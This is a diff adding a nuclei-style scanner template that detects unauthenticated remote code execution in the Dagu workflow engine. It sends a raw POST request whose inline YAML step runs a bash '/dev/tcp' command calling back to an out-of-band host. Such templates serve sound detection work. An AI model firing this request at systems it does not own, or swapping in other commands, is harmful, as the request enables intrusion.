@@ -1,0 +1,44 @@
+id: dagu-rce
+name: Dagu Workflow Engine - Remote Code Execution
+author: omarkurt
+severity: critical
+description: Dagu (<= 1.30.3) ships with authentication disabled by default. The POST /api/v2/dag-runs endpoint accepts inline YAML DAG specifications and immediately executes shell commands without credentials.
+tags:
+- dagu
+- rce
+- oob
+- unauth
+- vuln
+- nuclei
+references:
+- https://github.com/dagu-org/dagu
+- https://vulnerabletarget.com/vt-dagu
+- https://github.com/advisories/GHSA-6qr9-g2xw-cw92
+info:
+  cwe-id: CWE-306
+  cvss-score: 9.8
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+  remediation: Upgrade to a patched version.
+  imported-from: nuclei
+variables:
+  dag_name: DHV5k7kb
+requests:
+- raw:
+  - 'POST /api/v2/dag-runs HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/json
+
+
+    {"name":"vt-DHV5k7kb","spec":"steps:\n  - name: oob\n    command: bash -c ''echo vt > /dev/tcp/{{interactsh-url}}/80''\n"}'
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(body, "dagRunId")
+    - contains(content_type, "application/json")
+    - contains(interactsh_protocol, "http") || contains(interactsh_protocol, "dns")
+    - status_code == 200
